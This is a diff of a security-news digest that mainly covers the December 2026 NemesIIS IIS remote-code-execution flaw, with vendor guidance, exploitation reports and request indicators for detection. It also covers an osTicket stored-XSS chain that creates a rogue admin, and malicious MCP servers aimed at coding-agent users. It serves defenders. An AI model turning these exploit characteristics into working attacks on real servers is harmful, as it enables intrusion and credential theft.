+Please refer to the guidance below for Sophos EDR and XDR. We will continue to update this page as the situation changes if any additional actions are recommended for this product.
 
-Scans now detect NemesIIS. Tenable has released plugins to detect the CVE on Windows systems.
+Use the Threat Hunt Assistant. It is your NemesIIS threat hunting expert, trained on the latest Sophos intelligence and improving continuously.
 
-Find exposed servers. Open the latest external vulnerability and attack surface management reports in Report History. Look for internet-facing IIS hosts, including servers nobody had on the asset list.
-
-Check scan scope. Confirm that all your organization's domains and external IP addresses are in scope, or exposed servers won't appear in the reports. See Managed Risk setup.
-
-Request an on-demand scan. Submit a Managed Risk case in Fusion or move your weekly scheduled external scan to an earlier date.
+Learn where to find it, which prompts to use, and next steps if a threat is detected: Threat Hunt Assistant
 
 ### [NemesIIS (CVE-2026-142748) – Sophos MDR Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-mdr-guidance)
 2026-12-11 · Sophos Blogs · Sophos
@@ -3620,17 +3617,6 @@ Turn on Active Threat Response (ATR) and Synchronized Security. Set ATR to log a
 
 Log it and review it. Turn on full logging on web rules and send logs to Sophos Central or your SIEM. Check inbound traffic since Dec 8, using Netflow in Fusion if logs have rotated. A quiet log does not mean a clean server. Customers not on Fusion can still search for firewall tables for up to 90 days of telemetry.
 
-### [NemesIIS (CVE-2026-142748) – Sophos EDR and XDR Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-edr-and-xdr-guidance)
-2026-12-11 · Sophos Blogs · Sophos
-
-> Use the Threat Hunt Assistant
-
-Please refer to the guidance below for Sophos EDR and XDR. We will continue to update this page as the situation changes if any additional actions are recommended for this product.
-
-Use the Threat Hunt Assistant. It is your NemesIIS threat hunting expert, trained on the latest Sophos intelligence and improving continuously.
-
-Learn where to find it, which prompts to use, and next steps if a threat is detected: Threat Hunt Assistant
-
 ### [NemesIIS (CVE-2026-142748) – Sophos Endpoint Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-endpoint-guidance)
 2026-12-11 · Sophos Blogs · Sophos
 
@@ -3653,6 +3639,21 @@ Protect Network Traffic ->
 Prevent malicious network traffic with packet inspection (IPS).
 
 Where possible, switch on the XDR trial. It lets you hunt with the Threat Hunt Assistant (see below). If you have issues, contact support.
+
+### [NemesIIS (CVE-2026-142748) – Sophos Managed Risk Guidance](https://www.sophos.com/en-us/blog/nemesiis-cve-2026-142748-sophos-managed-risk-guidance)
+2026-12-11 · Sophos Blogs · Sophos
+
+> Open the latest external vulnerability and attack surface management reports in Report History
+
+Please refer to the guidance below for Sophos Managed Risk. We will continue to update this page as the situation changes if any additional actions are recommended for this product.
+
+Scans now detect NemesIIS. Tenable has released plugins to detect the CVE on Windows systems.
+
+Find exposed servers. Open the latest external vulnerability and attack surface management reports in Report History. Look for internet-facing IIS hosts, including servers nobody had on the asset list.
+
+Check scan scope. Confirm that all your organization's domains and external IP addresses are in scope, or exposed servers won't appear in the reports. See Managed Risk setup.
+
+Request an on-demand scan. Submit a Managed Risk case in Fusion or move your weekly scheduled external scan to an earlier date.
 
 ### [NemesIIS (CVE-2026-142748): Remote code execution in IIS](https://securitylabs.datadoghq.com/articles/nemesiis-exploitation-and-detection/)
 2026-12-11 · Datadog Security Labs
@@ -10401,7 +10402,7 @@ The CyberWire is a production of N2K Networks, your source for strategic workfor
 Attackers have exploited a critical, unauthenticated remote code execution vulnerability dubbed NemesIIS, affecting Microsoft's IIS and .NET Framework, to compromise more than 1,400 organizations within 36 hours of its disclosure, according to Huntress. Redmond disclosed the code-injection vulnerability, tracked as CVE-2026-142748, during December’s massive Patch Tuesday CVE dump, initially labeling it as “exploitation more likely.” Searchlight Cyber and OpenAI jointly reported the vulnerability to Microsoft on December 2. IIS is Microsoft's web server software for Windows, hosting websites and applications, including ASP.NET apps. The vulnerability allows attackers to execute code on affected servers without authenticating. It’s also “trivial” to exploit, security analysts tell us. “A single web request containing a specially crafted path is all that is required for exploitation,” watchTowr threat-intel analysts said on Wednesday. Because the issue exists in the ASP.NET runtime compilation pipeline - not in a specific application - third-party apps and frameworks that use this pipeline may also be affected. “It’s hard to overstate just how large the attack surface is for a vulnerability like this,” Jake Knott, head of threat intelligence at exposure management firm watchTowr, told The Register. “ASP.NET on the .NET Framework is everywhere and has been for decades, powering everything from bespoke internal web applications and hobby deployments to some of the largest enterprise applications and software out there.” Soon after Microsoft published its Patch Tuesday fix, VulnCheck released a root-cause analysis with a basic proof-of-concept exploit, and Searchlight Cyber published a full technical write-up a day later. Also on Wednesday, both the US Cybersecurity and Infrastructure Security Agency (CISA) and the UK’s National Cyber Security Centre (NCSC) warned that the bug was under attack. The NCSC “strongly urges” defenders to follow Microsoft’s upgrade guidance, and where possible, isolate affected systems and replace them with fully patched versions. Organizations should also restart affected servers after patching and investigate for signs of compromise, as applying the updates alone will not remove attackers who have already gained access. CISA set a Saturday deadline for American federal agencies to update their systems to fixed versions. Within a day of the flaw's disclosure, private security firms began reporting widespread exploitation. As of 2100 UTC, Huntress analysts told The Register that they have observed 1,579 compromised IIS servers across 1,437 organizations. So far, no one has attributed these attacks to a specific criminal group or multiple named groups. Post-exploitation activity includes enumeration commands, cryptominers, privilege escalation tools, credential harvesting - specifically AWS credentials and secrets - webshells, and Cobalt Strike beacons. “The window where attackers were just running whoami and poking around closed fast,” Ben Bernstein, Huntress cybersecurity advisors manager, told The Register. “Our SOC is now seeing active post-exploitation across these incidents, including webshells, XMRig cryptominers, GodPotato for privilege escalation to SYSTEM, and targeted searches for AWS keys and ASP.NET machine keys inside web directories.” GodPotato is a Windows privilege escalation tool that allows attackers with existing service-level account privileges to elevate to SYSTEM control. “In several incidents, actors are also pulling down NukeRAT, an open-source C2 framework, to maintain access,” Bernstein added. “Given how trivial it is to fire off an exploit for NemesIIS, we are likely looking at a mix of automated scanners, AI-assisted tools, and human operators rushing to claim footholds before organizations patch, setting the stage for follow-on attacks like ransomware.” Mandiant CTO Charles Carmakal also weighed in on Wednesday, warning that the Google-owned incident response biz is aware of active exploitation, and urging organizations to apply Microsoft's .NET Framework patches “as soon as possible” and also restart affected servers. “Given the active exploitation, even if you patch your systems today, please examine your IIS systems for evidence of compromise and unexpected files on disk,” Carmakal said on LinkedIn. “Some incidents involve the theft of the ASP.NET machineKey. You may need to rotate the machine keys and any exposed application secrets after patching. Patching alone will not eradicate post-exploitation access or prevent attackers from using stolen machine keys to regain code execution via ViewState.” Microsoft declined to answer The Register’s inquiries, including how many organizations have been compromised. In an emailed statement, a spokesperson urged customers to “promptly install the applicable updates to help keep their systems secure.” We will update this story as we learn more.®
 
 ### [Open-sourcing the new security-audit skill: Built from the bugs we found and the ones we missed](https://blog.cloudflare.com/new-security-audit-skill/)
-2026-12-09 · Cloudflare Security · Cloudflare
+2026-12-09 · Cloudflare Blog · Cloudflare
 
 > We see AI-driven exploitation in our own bug bounty reports, and we know we’re not the only ones
 
@@ -10681,31 +10682,6 @@ A request path over about 260 characters with runs of three or more dots between
 URL-encoded Unicode quote characters (%E2%80%9C, %E2%80%9D, %EF%BC%82) and line separators (%E2%80%A8, %E2%80%A9) in the path.
 
 Requests that reference WinSxS ASPX files through the URL. The WinSxS directory name varies by build, so expect several attempts with different directory names from the same source.
-
-### [NemesIIS - patch your Microsoft IIS servers immediately, (Wed, Dec 9th)](https://isc.sans.edu/diary/rss/33592)
-2026-12-09 · SANS ISC
-
-> The reason is that an attacker could have dumped your MachineKey and use to to achieve RCE through deserialization (which is there "as a feature") even after you patch
-
-EDIT: since the full RCE exploit is out, and this can be easily made wormable, we are raising Infocon to YELLOW.
-
-While we have been flooded with various security vulnerabilities in last few weeks (or is it months?), there was one vulnerability patched yesterday which definitely needs your attention!
-
-The vulnerability is NemesIIS (CVE-2026-142748), which is a Pre-Authentication Remote Code Execution (RCE) vulnerability in the ASP.NET runtime compilation pipeline on Microsoft IIS.
-
-Microsoft released the patch in the December’s bundle (yesterday!) and what needs to be stressed out is that *EVERY* Microsoft IIS server that runs ASP.NET on .NET framework without these patches is vulnerable. The only case you are not vulnerable is if you installed the patch, or if you are running ASP.NET Core and .NET 5 or later.
-
-A Proof of Concept exploit has been published, and a real code execution exploit can be easily achieved (and they are already floating around), here’s a screenshot of a compromised Microsoft IIS server in a real-world setup by my colleague Danko:
-
-While this is running as a defaultapppool account, escalation to SYSTEM is trivial because (as you can see on this screenshot), the account has by default the SeImpersonatePrivilege privilege. In other words – if your IIS server is accessible, and not patched, getting SYSTEM on it is trivial.
-
-We’ve seen a lot of vulnerabilities posted recently where real world exploitation was questionable or difficult (or required you to send gigabytes of traffic). This one is easy, comes in one request and extremely dangerous. PATCH PATCH PATCH
-
-Oh yes - I almost forgot. If your server is publicly exposed, and you didn't patch I also suggest that you change your MachineKey. The reason is that an attacker could have dumped your MachineKey and use to to achieve RCE through deserialization (which is there "as a feature") even after you patch!
-
--- Bojan @bojanz INFIGO IS
-
-(c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
 
 ### [NemesIIS and IIS2Bleed: Critical Microsoft IIS Flaws Put Web Servers at Risk](https://www.security.com/threat-intelligence/nemesiis-iis2bleed-iis-vulnerabilities)
 2026-12-09 · Broadcom/Symantec Blog · Broadcom / Symantec
@@ -12773,65 +12749,6 @@ Disclosure Timeline
 2026-10-28 - Vulnerability reported to vendor
 
 2026-12-09 - Coordinated public release of advisory
-
-### [December Patch Tuesday report: Year closes with Microsoft having fixed almost 6,500 holes, an annual record](https://www.csoonline.com/article/4258156/december-patch-tuesday-report-year-closes-with-microsoft-having-fixed-almost-6500-holes-an-annual-record.html)
-2026-12-09 · CSO Online
-
-> The most serious is a critical Exchange Server spoofing vulnerability with a CVSS severity rating of 9
-
-Microsoft patched nearly 6,500 CVEs this year, a 474% increase over 2025’s total of 1,130 CVEs and shattering the previous record of 1,261 set in 2020.
-
-The total includes 1,329 released today in the December Patch Tuesday roundup. The most serious is a critical Exchange Server spoofing vulnerability with a CVSS severity rating of 9.3 that Microsoft revealed on Sunday.
-
-“We’ve entered a new paradigm across Patch Tuesday, Oracle Critical Patch Update, and other security releases as AI has redefined vulnerability research and discovery by enabling researchers to find bugs faster through advancements in both frontier and open-weight models,” said Satnam Narang, senior staff research engineer at Tenable. “What used to be a yearly record has become a monthly record, with no signs of stopping. If the rate of the last few months of this year continues (about 1,269 CVEs per month), 2027 is likely to see anywhere between 12,000 to 15,000 CVEs patched, which would represent an 86% to 135% increase.”
-
-But, he added, “while we are certainly floored by the sheer number of CVEs patched each month, the actual number of CVEs that impact most organizations remains smaller by comparison.”
-
-Separately, SAP issued two Security Notes about flaws with a CVSS score of 10 which must be addressed immediately. One plugs a hole allowing unauthenticated access in SAP Commerce Cloud yForms.
-
-However, researchers at Onapsis pointed out that the vulnerability exists only if specific modules are enabled and the affected component is externally accessible. The patch restricts external access so customers must rebuild and deploy the application after upgrading.
-
-The other Security Note addresses an authorization bypass vulnerability in versions through 3.12.1 of the API gateway in SAP BTP Kyma Runtime. The problem, says Jonathan Stross, senior product manager for cybersecurity R&I at Pathlock, is that overlapping permissive and restrictive API rules can leave a protected service accessible without a login. Onapsis says an unauthenticated attacker could reach protected functionality and read backend data or modify records.
-
-Microsoft patches
-
-Among the Microsoft patches released today were two zero days that were publicly disclosed earlier. Neither is known to be actively exploited. The Microsoft Entra Connect Elevation of Privilege Vulnerability (CVE-2026-20961) lets an attacker who can edit on premises Active Directory accounts hijack a privileged Entra ID account and take administrator control of the cloud tenant. The Windows Narrator Elevation of Privilege Vulnerability (CVE-2026-135312) lets someone with physical access bypass the lock screen and run code, with no password needed. Both are rated Important, but, noted Jack Bicer, director of vulnerability research at Action1, public disclosure shortens the time attackers need to act.
-
-“The bigger story,” he added, “is the number of flaws that need no login and no clicks.” Several score 9.8 in severity, including the Windows Kerberos Remote Code Execution Vulnerability (CVE-2026-132566), the Windows OLE Remote Code Execution Vulnerability (CVE-2026-135353), the Microsoft QUIC Remote Code Execution Vulnerability (CVE-2026-135352), the .NET Framework Remote Code Execution Vulnerability (CVE-2026-142748), and the Microsoft Defender Remote Code Execution Vulnerability (CVE-2026-135332).
-
-Collaboration servers are hit hard, Bicer said. SharePoint has two 9.8 flaws, and Exchange has four. Core network services follow, with unauthenticated code execution in Windows DNS, RRAS, and the Line Printer Daemon service.
-
-IT and security executives should focus on five items, Bicer said: The Windows Kerberos Remote Code Execution Vulnerability, because it threatens domain controllers without any login; the Exchange Server Remote Code Execution Vulnerability (CVE-2026-118158), because it can be triggered by sending an email; the SharePoint Remote Code Execution Vulnerability (CVE-2026-130196), because it is rated more likely to be exploited; the Entra Connect Elevation of Privilege Vulnerability (CVE-2026-20961), because it is already public and turns a single on premises foothold into control of the cloud tenant; and the Windows Hyper-V Elevation of Privilege Vulnerability (CVE-2026-144371), because it puts every virtual machine on a host at risk without credentials.
-
-“Ask for patch status on these by Friday,” Bicer said, “not at the next monthly review.”
-
-‘Risky dependence on small number of vendors’
-
-“The record number of vulnerabilities Microsoft has disclosed this year, combined with the latest outages from Microsoft and other companies, shows how risky our dependence on a small number of companies for critical services has become, said AJ Grotto, research scholar at the Centre for International Security and Co-operation and a former senior White House director for cyber policy.
-
-“As the number of disclosed vulnerabilities grows, so does the risk to our systems and the burden on the teams responsible for protecting them,” he said. “Going forward, organizations need to take a closer look at how much they can rely on single vendors to ensure their defenses can keep up and they aren’t exposed to single points of failure.”
-
-Threat actors often take advantage of holes in remote access management platforms; Nick Carroll, head of the ShadowScout Team at Nightwing, pointed out the unauthenticated TeamViewer client vulnerability chain with a CVSS rating of 10. TeamViewer bulletin TV-2026-1017 (CVE-2026-25690) describes a chain that can allow unauthenticated remote code execution in TeamViewer Remote, Tensor, and ONE clients with no user interaction. No exploitation is reported yet, Carroll notes, but clients often run with admin rights on IT endpoints and jump hosts, and QuickSupport/Portable binaries frequently sit outside patch tooling.
-
-Admins should upgrade all TeamViewer clients (Full, Host, QuickSupport, Portable, and Windows ARM) on Windows/macOS/Linux to version 15.84.7 or later, and move mobile/SDK/legacy builds to the fixed versions listed in the TeamViewer bulletin, Nightwing said. It recommended using EDR/file inventory to find unmanaged QuickSupport/Portable executables, and stopping TeamViewer services if the software can’t be updated immediately.
-
-It also advised admins to enforce AppLocker/WDAC to block adhoc TeamViewer binaries in user directories and review incoming connection logs for unexpected sessions prior to December 7.
-
-SAP Security Notes
-
-In addition to the two CVSS 10 maximum severity vulnerabilities described above, SAP issued warnings about several vulnerabilities rated 9 or above. Security Note #383482, with a score of 9.9, addresses a missing authorization check vulnerability and insufficient input validation in remote-enabled S4CRM functionality. According to Onapsis, a low-privileged attacker could submit crafted input that exploits an XSLT injection path to execute arbitrary code, with potential impact across confidentiality, integrity and availability. SAP has added authorization checks and detection that shuts down XSLT injection. The Note was initially released on November 10, 2026, and this update adds manual pre-implementation steps.
-
-SAP Security Note #3848885, with a CVSS score of 9.8, fixes a server-side template injection vulnerability in the third-party Seeburger Business Integration Suite bundled with SAP Global Trade Services. An unauthenticated attacker could send a crafted request to achieve remote code execution, potentially affecting data confidentiality, integrity and availability. Onapsis says the upstream correction is in Seeburger BIS 6.7.190 and later, and SAP code changes are not required.
-
-Development teams should check whether they use the SAP Cloud SDK for JavaScript OpenAPI Generator, says Pathlock’s Stross. A CVSS 9.6 issue can inject code into generated software when an affected generator processes a malicious OpenAPI specification, and development or build credentials could be exposed if that code runs, according to a GitHub advisory. The bug is patched in version 4.9.2; developers should regenerate affected clients after patching. There is no workaround.
-
-SAP Security Note #3804938, with a CVSS score of 9.1, patches a memory corruption vulnerability in SAP HANA’s network protocol handler. Onapsis says an unauthenticated attacker with access to the SQL port could trigger an indexserver crash and expose a certain number of bytes from the network receive buffer, which may contain incoming traffic such as SQL statements. The patch adds boundary validation and is available for SAP HANA 2.0 SPS 07 revision 79.11 and SPS 08 revision 89.05, with corresponding later revisions also covered. SAP HANA Cloud instances have already been updated, while on premises customers should apply the applicable correction and restrict SQL-port network access if they need an interim mitigation.
-
-Linux kernel issues
-
-Three high-severity networking flaws in the Linux kernel have been disclosed, said Nick Carroll of Nightwing. However, the latest kernel version, 5.10.276, doesn’t contain fixes for the vulnerabilities, leaving systems running kernel versions 5.10/5.15 exposed.
-
-Carroll said Linux admins and developers should confirm with their Linux vendor that kernel packages include fixes for CVE-2026-143532 (local TCP port hijack), CVE-2026-139219 (AF_PACKET refcount overflow/priv-esc), and CVE-2026-143136 (GRO UAF/memory corruption), then verify hosts have actually rebooted into patched kernels (uname -r or livepatch). For upstream/self-compiled kernels, move to versions where all three bugs are fixed or validated via backports. Drop NET_RAW where possible, Carroll added, restrict unprivileged user namespaces, and monitor for excessive AF_PACKET socket creation. Inventory any upstream 5.10/5.15 kernels (including virtual appliances) and obtain written backport assurances or set migration deadlines.
 
 ### [Microsoft Patches 1,300+ Flaws, Warns of Exchange Zero-Day](https://krebsonsecurity.com/2026/12/microsoft-patches-1300-flaws-warns-of-exchange-zero-day/)
 2026-12-09 · Krebs on Security
@@ -21056,59 +20973,6 @@ Read the Full Report
 
 Explore complete architectural breakdowns, enterprise telemetry, and strategic guidance for engineering teams in the AI Offensive Security Report.
 
-### [One email could plant a rogue osTicket admin, and the patch won’t evict it](https://www.csoonline.com/article/4257936/one-email-could-plant-a-rogue-osticket-admin-and-the-patch-wont-evict-it.html)
-2026-12-08 · CSO Online
-
-> A single email to an osTicket help desk could allow an unauthenticated attacker to plant code in a support ticket and use a staff member’s session to create a rogue...
-
-A single email to an osTicket help desk could allow an unauthenticated attacker to plant code in a support ticket and use a staff member’s session to create a rogue administrator account that remains active even after the malicious ticket is deleted, according to research shared exclusively with CSO.
-
-The vulnerability, tracked as CVE-2026-144337, is a stored cross-site scripting (XSS) flaw involving collaborator names extracted from the “to” and “cc” fields of incoming emails.
-
-The vulnerability affects osTicket 1.9.3 through 1.17.8 and 1.18.0 through 1.18.4, according to an advisory published December 4 by VulnCheck, the CVE Numbering Authority that coordinated the disclosure. An attacker needs no helpdesk account, but a staff member must preview the poisoned ticket, the advisory said.
-
-VulnCheck rated the flaw 8.6 High under CVSS 4.0, and the CVE record lists 9.3 Critical under CVSS 3.1. osTicket released fixed versions 1.18.5 and 1.17.9 on GitHub on December 2.
-
-Rahul Karne, an independent cybersecurity researcher and IEEE senior member who is credited with discovering the flaw, shared his lab findings and a review of the patched code with CSO. He said the fix closes the reported hole but leaves the code that caused it unchanged. VulnCheck also credited researchers at Positive Technologies, who reported the issue independently.
-
-“Every helpdesk has to accept email from strangers. Here, one email to that public address was enough to plant code that later ran with an administrator’s access,” Karne told CSO.
-
-The disclosure comes as Microsoft deals with an actively exploited Exchange Server flaw in which a crafted email runs a script in a user’s Outlook on the web session, Microsoft said in its advisory.
-
-“Helpdesks are built to take input from people the organization doesn’t know,” said Sakshi Grover, research director for cybersecurity services at IDC Asia/Pacific. Attackers favor that route because it needs no stolen credentials and no exposed management port, she said. “It only needs an inbox that’s meant to be public.”
-
-A fix at the surface
-
-osTicket can add anyone copied on an incoming email as a ticket collaborator, a setting Karne said is on by default. The software cleans a collaborator’s display name and then decodes it, undoing the cleaning, so a Cc name carrying double-encoded HTML is stored as live code and rendered in the staff ticket preview, the VulnCheck advisory said.
-
-osTicket’s fix, published on GitHub, escapes collaborator names where the previews and the reply form display them. The line in osTicket’s code that cleans and then decodes names is unchanged in version 1.18.5, the project’s source code shows.
-
-Karne said his review of the patched code found at least four more places where user names appear to reach the page without proper escaping. He has not confirmed whether any can be exploited end-to-end, and he plans to report them through VulnCheck.
-
-The pattern is not new to osTicket. SonarSource wrote in 2024 that a stored XSS flaw, CVE-2023-46967, came from osTicket rewriting text after its sanitizer had cleaned it, a mistake it called “desanitization.”
-
-“This is not the first osTicket bug this year to come in through an email display name. The June fix covered the sender’s name. It did not cover the names in Cc,” Karne said, referring to CVE-2026-38444.
-
-osTicket did not immediately respond to a request for comment.
-
-What the lab did and did not show
-
-Karne said he tested osTicket 1.18.4 in a local Docker environment, not on a live helpdesk. After he opened the poisoned ticket’s preview as an administrator, his script created an active administrator account, which survived deletion of the ticket and worked from a separate browser, he said.
-
-Staff normally open the preview by resting the pointer on a ticket number, Karne said, which loads it into a page whose security policy allows inline scripts. In a standalone test under that policy, an inline test script ran, he said. He has not tested the full chain from incoming email to hover preview or the attack against an ordinary agent account.
-
-Patching won’t evict an intruder
-
-Karne advised upgrading to 1.18.5 or 1.17.9 or, where that is not possible, switching off automatic collaborator adding.
-
-“Upgrading stops new attacks. It does not remove a name that was already planted or an admin account that was already created, so check for both,” he said.
-
-He recommended checking collaborator records for HTML or encoded markup and reviewing administrator accounts for unauthorized additions.
-
-Grover pointed out that “patched” and “safe” are not the same. “A patch fixes the vulnerability going forward. It does nothing about what an attacker did before it was applied,” she said. For helpdesks left exposed and unpatched, she advised auditing admin and agent accounts and rotating staff passwords, session tokens, API keys and the helpdesk’s mail credentials, since a script running in an admin’s session could have read any of them.
-
-Karne’s Shodan searches on December 5 returned 737 results tied to affected releases, and Censys returned 617 hosts a day later. Neither count confirms a vulnerable system, he said, because scans cannot show whether a helpdesk accepts email or has the setting on. osTicket says more than 15,000 businesses use the software. Karne said he knew of no exploitation in the wild as of December 5. The flaw is not listed in CISA’s Known Exploited Vulnerabilities catalog, and Karne’s proof-of-concept code is public on GitHub.
-
 ### [Schneider Electric Oracle Java SE and OpenJDK](https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-04)
 2026-12-08 · CISA Advisories
 
@@ -25282,91 +25146,6 @@ For NuGet, staged publishing addresses longstanding operational problems that ha
 
 The next improvements will determine how much of the original vision NuGet ultimately delivers, particularly simultaneous package availability, stronger authentication at promotion, and reliable handling of large staged releases.
 
-### [⚡ Recap: Exchange 0-Day, iPhone Exploit Kits, AI-Powered Attacks, Fake MCP Servers and More](https://thehackernews.com/2026/12/weekly-recap-exchange-0-day-iphone.html)
-2026-12-07 · The Hacker News
-
-> ⚡ Threat of the Week New Microsoft Exchange 0-Day Under Attack — A critical Microsoft Exchange Server spoofing vulnerability (CVE-2026-145693, CVSS score: 9
-
-How much can go wrong while you're doing everything you're supposed to? Reading your work email, installing a tool with good reviews, visiting a familiar website, or paying for a newspaper subscription. All fairly boring activities. All feature in this week's security news.
-
-What's worth paying attention to is how little some of these attacks need from the victim. Even the software we use to get work done can turn against us through an automatic update. And while attackers are getting better at putting AI to work, researchers are using it to find weaknesses in the very things we've spent years teaching people to trust, including encryption.
-
-Some of the problems below are already being exploited. Others are still being understood. A few might change what we consider safe in the first place. Here's what happened.
-
-⚡ Threat of the Week
-
-New Microsoft Exchange 0-Day Under Attack — A critical Microsoft Exchange Server spoofing vulnerability (CVE-2026-145693, CVSS score: 9.3) has come under active exploitation, Microsoft has confirmed. "An unauthenticated attacker could send a specially crafted email to an affected Exchange Server mailbox," the tech giant said. "When a user views the message in Outlook on the web, the attacker could execute script [sic] in that user's session and read or send mail as that user." Microsoft is recommending that users apply the same mitigation used for CVE-2026-42897, another vulnerability that was confirmed as exploited in May 2026. There are currently no details available about the nature of the exploitation activity or who is behind it.
-
-AI Adoption In Practice: What Real Usage Data Reveals About Risk [Report]
-
-AI is now embedded in everyday workflows and connected to email, documents, and code. Nudge Security's research on actual AI use found a median of 27 unique AI tools per organization, with OpenAI or Anthropic integrations in 74% of orgs. Get the report and a practical AI governance checklist.
-
-Download the Report ➝
-
-🔔 Top News
-
-Anthropic and OpenAI Disclose Cryptography Weaknesses — Unreleased models from Anthropic and OpenAI separately found weaknesses in some of the cryptography that protects the internet. "The weaknesses are in the underlying mathematics and have always existed," the companies said in a joint statement. "These findings do not affect NIST's post-quantum standards and they aren’t an immediate threat to the public." These discoveries, in turn, have triggered calls for accelerating the transition to post-quantum cryptography (PQC) and combat the risk by harvest now, decrypt later (HNDL) attacks. "Delaying modernization exposes sensitive information, increases costs, and disrupts critical mission systems," the U.S. National Security Agency (NSA) said. "Adversaries are already collecting encrypted information to decrypt once the capabilities become available." In its own alert, the U.S. Cybersecurity and Infrastructure Security Agency said: "Our current assessment, in consultation with these technology companies, is that recent SI advances do not present an immediate and widespread threat to that cryptography. However, with the rapid evolution of SI and the tremendous capabilities being developed, it is incumbent upon industry and the government to work together to expeditiously upgrade our digital infrastructure and cybersecurity capabilities, with the interests of the American people front of mind." In response, Google said Chrome will stop trusting digital certificates issued by certificate authorities using ECDSA P-256 keys on March 15, 2027, as the company accelerates its transition to PQC, while Mozilla said it "will continue to prefer X25519MLKEM768 where possible, but promote the use of the stronger P-384 elliptic curve ahead of X25519 and P-256 where hybrid PQ is unavailable." Anthropic and OpenAI also said they are "aggressively" moving their systems to advanced cryptography standards by the first half of 2027, with critical systems migrating sooner. Several other tech companies, including Amazon, Apple, Cloudflare, Google, Microsoft, and Oracle, have backed the U.S. government ‌guidance, urging organizations to swiftly adopt advanced encryption standards across their systems. Some of the other companies to issue PQC guidance and transition roadmap include Amazon Web Services, Citrix, Cloudflare, Google Cloud, IBM, Let's Encrypt, Ping Identity, Visa, and VMware. The U.S. National Institute of Standards and Technology (NIST), in a statement of its own, said it "remains confident in the security of our post-quantum cryptography standards," but said it "will soon release a revised and more aggressive deprecation timeline that emphasizes PQC deployment." Cryptographer Bruce Schneier has also revealed that "I just heard from a reliable source that ECC P-256 was broken" (or weaker than previously thought). The concerns over AI's ability to break encryption have sent the price of bitcoin plummeting to as low as $40,906.74 on Saturday, before recovering slightly. In tandem, Reuters reported that the NSA is mulling sweeping restrictions on AI-powered cryptography research by AI companies due to mounting concerns over the ability of AI to find weaknesses in the encryption algorithms.
-
-U.K. to Ban Hospitals, Schools, and Critical Infrastructure From Making Ransom Payments — The U.K. government announced plans to bar public sector entities and critical national infrastructure (CNI) providers from paying ransomware gangs in an attempt to tackle cybercrime and cut the financial motive that underpins the scheme. The professed objective is to "undercut the lucrative business model that fuels the crime, making critical sectors a less attractive target and deterring criminals," and to make the U.K. the "hardest place in the world to conduct ransomware cyber attacks." According to the BBC, the same ban will apply to data-only extortion attacks, and organizations that fail to comply will be hit with sanctions, including fines.
-
-WhatsApp to Force iPhone Users to Update iOS — Meta-owned WhatsApp urged Apple iOS users to update their devices to the latest version following the discovery of malware being used to infect vulnerable iPhones running older versions of the mobile operating system. WhatsApp said it will log users out of their accounts when signs of compromise are detected, require users to update iOS before signing back in, and show an in-app warning to people still using vulnerable iOS versions. The company also said it will require all users running a vulnerable iOS version to update, even if it hasn't detected signs of an attack. WhatsApp told The Hacker News that it's concerned about the use of exploit kits like Coruna and DarkSword to deliver malware capable of conducting information and cryptocurrency wallet theft. What makes this warning different from older spyware stories is the scale. In the past, attacks like these were restricted to journalists, activists, and politicians. Now, leaked iOS exploit kits are being spread through online ads, hijacked websites, and phishing links that can reach anyone. "DarkSword reflects a fundamental shift: mass exploitation via compromised websites, allowing attackers to infect devices simply when users visit malicious or compromised pages," Holland & Knight said earlier this March. "This means exploits are no longer confined to high-value individuals. Users may be compromised simply by visiting a legitimate but compromised website, effectively rendering traditional phishing awareness training insufficient as a primary defense."
-
-Surge in AI Attacks Prompt Warnings — AI-powered security tools like ARTEX, CAIRN, and CyberStrikeAI have gained prominence in recent months due to abuse from threat actors. In a report published today, Huntress said it has identified "activity that we assess is linked to ARTEX in at least four incidents" since November 15, 2026. The widespread abuse of such tools has prompted a warning from the U.S. Federal Bureau of Investigation (FBI) about AI (or SI, short for super intelligence)-enabled cyber attacks. "Threat actors have weaponized SI to conduct agentic attacks — using ARTEX and other SI frameworks — to streamline multiple phases of cyber intrusions, from reconnaissance through data exfiltration," the FBI said. "Since at least October 2026, malicious cyber actors have conducted SI-enabled campaigns targeting organizations globally across multiple critical infrastructure sectors, including government and law enforcement." While threat actors have long abused legitimate offensive security tools like Cobalt Strike, AI-driven uses multi-agent workflows to execute attacks at machine speed and chain together reconnaissance, exploitation, and follow-on tasks. The agentic nature of the attack loop means that every time a step in the attack fails, the operation can adapt and iterate on current processes until it becomes successful. At the same time, such attacks can be uneconomical and noisy. That said, human operators generally still remain responsible for choosing targets and directing operations, but automation allows attackers to move much faster. In some cases, "less than three hours passed between selecting a target and gaining privileged access to cloud systems, including infrastructure-, platform- and software-as-a-service (IaaS, PaaS, and SaaS)." The ongoing cyber attacks are part of a broader set of AI-enabled threat activity that has come to light in recent weeks.
-
-Fake MCP Servers on GitHub Target Claude and Cursor Users with Malware — Malicious Model Context Protocol (MCP) servers on GitHub have been found to run a private stealer called Beretta and a clipboard hijacker on Windows when a coding agent such as Claude, Cursor, or Cline starts them. According to Apiiro, the MCP servers belong to MIOU, which had 36 live GitHub repositories. "MIOU's MCP servers pose as tools for Lighter and Aster, decentralized exchanges for crypto futures. Both exchanges reward active traders with points toward a token airdrop, and the servers let Claude check a wallet's volume, points and airdrop eligibility," Apiiro said. "Anyone who wants that likely trades actively, with a funded wallet on the same machine, which is exactly what a stealer and a clipper are after."
-
-Hugging Face and GitHub Targeted With Fake Game Cheat Malware Lures — HuggingFace has disabled several Spaces after research from JFrog found 3,501 Hugging Face Spaces linked to 1,559 GitHub repositories promoting alleged game cheats that deliver malware. "The Spaces and repositories work together to steer users toward malicious downloads and setup instructions, putting their accounts and personal data at risk," JFrog said. "We also identified 201 model repositories on accounts in this network." The attackers also manipulated GitHub's popularity metrics, using hundreds of thousands of fake stars using a network of fake accounts, to make the malicious repositories appear more legitimate. One such tool, Peroxide Script GUI, claims to be a Roblox scripting and automation tool. The Spaces page directed users to a GitHub repository, which then employed ClickFix-style lures to trick users into installing a Windows information stealer targeting browser credentials, session cookies, Steam and Roblox tokens, clipboard contents, and screenshots. The campaign is the latest example of how attackers are abusing the credibility and reach of legitimate AI-development platforms to distribute malware.
-
-‎️‍🔥 Trending CVEs
-
